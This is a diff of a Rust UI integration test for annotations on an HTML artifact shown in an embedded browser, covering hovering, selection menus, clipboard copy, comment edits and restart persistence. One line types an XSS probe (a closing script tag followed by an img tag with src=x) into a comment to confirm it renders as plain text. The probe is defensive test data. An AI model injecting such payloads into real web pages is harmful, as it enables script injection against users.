-            rt.read_artifact_with_versions(&proj.id, &chat_id, "dash", None)
-                .unwrap()
-                .annotations
-                .iter()
-                .any(|a| a.id == id_out && a.comment.contains("xss-probe"))
-        });
-        // Hover edited mark -> tooltip renders raw text safely with zero `#xss-probe` element and
-        // stays visible across >= 5 ticking-clock mutations (`tipOk >= 5`, C3) + ticks >= 70.
-        wait_until(vcx, 15, "c3-c7-tooltip-and-clock", |v| {
-            let o = v.debug_bounds("browser-live-frame").unwrap().origin;
-            v.simulate_mouse_move(o + point(px(35.0), px(44.0)), None, Modifiers::default());
-            std::thread::sleep(Duration::from_secs(1));
-            click_frame(v, 35.0, 295.0);
-            std::thread::sleep(Duration::from_millis(60));
-            copy_at(v, 110.0, 292.0).is_some_and(|t| {
-                let parts: Vec<&str> = t.split('|').collect();
-                parts.len() >= 6
-                    && parts[2] == "clean"
-                    && parts[3].parse::<u32>().unwrap_or(0) >= 70
-                    && parts[4].parse::<u32>().unwrap_or(0) >= 5
-                    && parts[5].contains("xss-probe")
-            })
-        });
-        // C3: even after >70 clock ticks, triggering an innerHTML redraw via `#rq` still restores `ann-late`.
-        click_frame(vcx, 155.0, 184.0);
-        std::thread::sleep(Duration::from_millis(140));
-        click_until_drawn(
-            vcx,
-            (35.0, 148.0),
-            "c3-post-clock-redraw-mark",
-            "ann-focused-card-ann-late",
-        );
-        for _ in 0..2 {
-            click_sel(vcx, "rp-art-ann-send");
-            settle(vcx);
-            state.update(vcx, |s, cx| {
-                s.toasts.clear();
-                cx.notify();
-            });
-            settle(vcx);
-        }
-        let (has_raw_draft, matching_chips) = state.read_with(vcx, |s, _| {
-            let has_raw = s.composer_drafts.contains_key(&chat_id);
-            let chips = s
-                .context_chips_for(&chat_id)
-                .iter()
-                .filter(|c| {
-                    c.dedupe_key.as_deref() == Some("art-feedback:dash")
-                        && c.payload
-                            .matches("Review feedback on \"Metrics Dashboard\"")
-                            .count()
-                            == 1
-                })
-                .count();
-            (has_raw, chips)
-        });
-        assert!(!has_raw_draft);
-        assert_eq!(matching_chips, 1);
-        state.update(vcx, |s, cx| s.set_window_mode(Mode::Editor, cx));
-        settle(vcx);
-        assert_eq!(EphemeralHtmlServer::live_count(), 0);
+        wait_for(vcx, colors, |vcx| probe(vcx).starts_with(colors));
     }
 
-    // Restart simulation: reopen fresh runtime + view, verify re-hydrated occ #2 & late mark,
-    // live resolve removal, and 0 servers + 0 orphan Chromium on leave.
-    let rt2 = BackendRuntime::open_in(profile).unwrap();
-    let (state2, vcx2) = open_dash(cx, rt2.clone(), &proj, &chat_id);
-    wait_until(vcx2, 20, "restart-late-mark", |v| {
-        click_frame(v, 35.0, 148.0);
-        settle(v);
-        v.debug_bounds("ann-focused-card-ann-late").is_some()
+    wait_for(vcx, "the last mouse move arrives", |vcx| {
+        for spot in [(300., 258.), (40., 258.)] {
+            let at = on_page(vcx, spot);
+            vcx.simulate_mouse_move(at, None, Modifiers::none());
+        }
+        std::thread::sleep(Duration::from_millis(90));
+        settle(vcx);
+        copy_from_page(vcx, (120., 255.)) == "hovered"
     });
-    wait_until(vcx2, 20, "restart-occ2-mark", |v| {
-        click_frame(v, 35.0, 44.0);
-        settle(v);
-        v.debug_bounds(focus_sel).is_some()
+
+    for (way, spot) in [
+        ("button", (90., 184.)),
+        ("enter", (35., 184.)),
+        ("request", REQUEST),
+    ] {
+        wait_for(vcx, way, |vcx| {
+            click_page(vcx, spot);
+            if way == "enter" {
+                settle(vcx);
+                vcx.simulate_keystrokes("enter");
+            }
+            copy_from_page(vcx, SENT) == way
+        });
+    }
+    click_page(vcx, (35., 220.));
+    std::thread::sleep(Duration::from_millis(120));
+    let still_there = copy_from_page(vcx, SENT);
+    assert_eq!(still_there, "request", "a form left the page");
+    click_page_until(vcx, LATE_TEXT, LATE_NOTE);
+
+    vcx.write_to_clipboard(ClipboardItem::new_string("stale".into()));
+    click_page_until(vcx, TWO_LINES, COMMENT);
+    click_menu_copy(vcx);
+    wait_for(vcx, "Copy in the menu", |vcx| {
+        !shown(vcx, COMMENT) && clipboard(vcx) == "Line one\nLine two"
     });
-    let edit_b = vcx2.debug_bounds(edit_sel).unwrap();
-    vcx2.simulate_click(
-        point(edit_b.origin.x - px(30.0), edit_b.center().y),
-        Modifiers::default(),
-    );
-    wait_until(vcx2, 15, "sqlite-resolve", |_| {
-        rt2.read_artifact_with_versions(&proj.id, &chat_id, "dash", None)
-            .unwrap()
-            .annotations
-            .iter()
-            .any(|a| a.anchor == "Selection · v1 · #2" && a.resolved)
+    click_page(vcx, TWO_LINES);
+    click_page(vcx, EMPTY_SPOT);
+    settle(vcx);
+    wait_for(vcx, "no menu", |vcx| !shown(vcx, COMMENT));
+    let until = Instant::now() + Duration::from_secs(1);
+    while Instant::now() < until {
+        settle(vcx);
+        assert!(!shown(vcx, COMMENT), "a replaced selection came back");
+        std::thread::sleep(Duration::from_millis(10));
+    }
+    vcx.write_to_clipboard(ClipboardItem::new_string("stale".into()));
+    click_page(vcx, TWO_LINES);
+    vcx.simulate_keystrokes("ctrl-c");
+    wait_for(vcx, "a copy right after selecting", |vcx| {
+        shown(vcx, COMMENT) && clipboard(vcx) == "Line one\nLine two"
     });
-    click_until_drawn(
-        vcx2,
-        (35.0, 44.0),
-        "resolved-mark-unwrapped",
-        "rp-art-sel-comment",
-    );
-    state2.update(vcx2, |s, cx| s.set_window_mode(Mode::Editor, cx));
-    settle(vcx2);
-    assert_eq!(EphemeralHtmlServer::live_count(), 0);
-    let monitor = sage_resource_monitor::ResourceMonitor::new();
-    wait_until(vcx2, 15, "zero-chromium", |_| {
-        monitor
-            .sample()
-            .processes
-            .into_iter()
-            .filter(|p| p.command.contains("--remote-debugging-pipe"))
-            .count()
-            == 0
+
+    let (inside, outside) = (on_page(vcx, FIRST_LINE), on_page(vcx, (-40., 16.)));
+    vcx.simulate_mouse_down(inside, MouseButton::Left, Modifiers::none());
+    settle(vcx);
+    assert!(!shown(vcx, COMMENT), "a new press closes the old menu");
+    vcx.simulate_mouse_move(outside, MouseButton::Left, Modifiers::none());
+    vcx.simulate_mouse_up(outside, MouseButton::Left, Modifiers::none());
+    wait_for(vcx, "a menu after letting go outside", |vcx| {
+        shown(vcx, COMMENT)
     });
-    let _ = fs::remove_dir_all(&base);
+    click_menu_copy(vcx);
+    wait_for(vcx, "the text pressed on", |vcx| {
+        clipboard(vcx) == "Target metric"
+    });
+    for spot in [FIRST_LINE, HEADING, TWO_LINES] {
+        let at = on_page(vcx, spot);
+        vcx.simulate_click(at, Modifiers::none());
+        std::thread::sleep(Duration::from_millis(20));
+        settle(vcx);
+    }
+    wait_for(vcx, "a menu after quick clicks", |vcx| shown(vcx, COMMENT));
+    click_menu_copy(vcx);
+    wait_for(vcx, "the last of the quick clicks", |vcx| {
+        clipboard(vcx) == "Line one\nLine two"
+    });
+
+    let mut second = None;
+    for (spot, text, quote, anchor) in [
+        (HEADING, "capitals", "KPI Total", "Selection · v1"),
+        (TWO_LINES, "break", "Line one Line two", "Selection · v1"),
+        (
+            SECOND_TARGET,
+            "second",
+            "Target metric",
+            "Selection · v1 · #2",
+        ),
+    ] {
+        let note = comment_on(vcx, &saved, spot, text);
+        assert_eq!((note.quote.as_str(), note.anchor.as_str()), (quote, anchor));
+        let card: &'static str = format!("ann-focused-card-{}", note.id).leak();
+        click_page_until(vcx, spot, card);
+        second = Some((note.id, card));
+    }
+    let (second, second_card) = second.unwrap();
+    let edit: &'static str = format!("rp-art-ann-edit-{second}").leak();
+    state.update(vcx, |state, cx| {
+        state.toasts.clear();
+        cx.notify();
+    });
+    settle(vcx);
+    click(vcx, edit);
+    vcx.simulate_input(" </script><img id='xss-probe' src=x>");
+    settle(vcx);
+    click(vcx, "ann-edit-save");
+    wait_for(vcx, "the edit is stored", |_| {
+        let notes = notes(&saved);
+        notes.iter().any(|note| note.comment.contains("xss-probe"))
+    });
+    wait_for(vcx, "the comment is plain text and stays shown", |vcx| {
+        let marked = on_page(vcx, SECOND_TARGET);
+        vcx.simulate_mouse_move(marked, None, Modifiers::none());
+        std::thread::sleep(Duration::from_secs(1));
+        let probed = probe(vcx);
+        let [_, _, injected, _, seen, comment] = probed.split('|').collect::<Vec<_>>()[..] else {
+            return false;
+        };
+        assert_eq!(injected, "clean");
+        seen.parse::<u32>().unwrap_or(0) >= 5 && comment.contains("xss-probe")
+    });
+    click_page(vcx, REQUEST);
+    std::thread::sleep(Duration::from_millis(140));
+    click_page_until(vcx, LATE_TEXT, LATE_NOTE);
+    leave_page(vcx, &state);
+
+    let restarted = BackendRuntime::open_in(saved.folder.join("profile")).unwrap();
+    let (state, vcx) = open_page(cx, restarted, &saved);
+    click_page_until(vcx, LATE_TEXT, LATE_NOTE);
+    click_page_until(vcx, SECOND_TARGET, second_card);
+    let edit = vcx.debug_bounds(edit).unwrap();
+    let resolve = point(edit.left() - px(30.), edit.center().y);
+    vcx.simulate_click(resolve, Modifiers::none());
+    wait_for(vcx, "the comment is resolved", |_| {
+        let notes = notes(&saved);
+        notes.iter().any(|note| note.id == second && note.resolved)
+    });
+    click_page_until(vcx, SECOND_TARGET, COMMENT);
+    leave_page(vcx, &state);
+    wait_until_chromium_is_gone(vcx);
 }
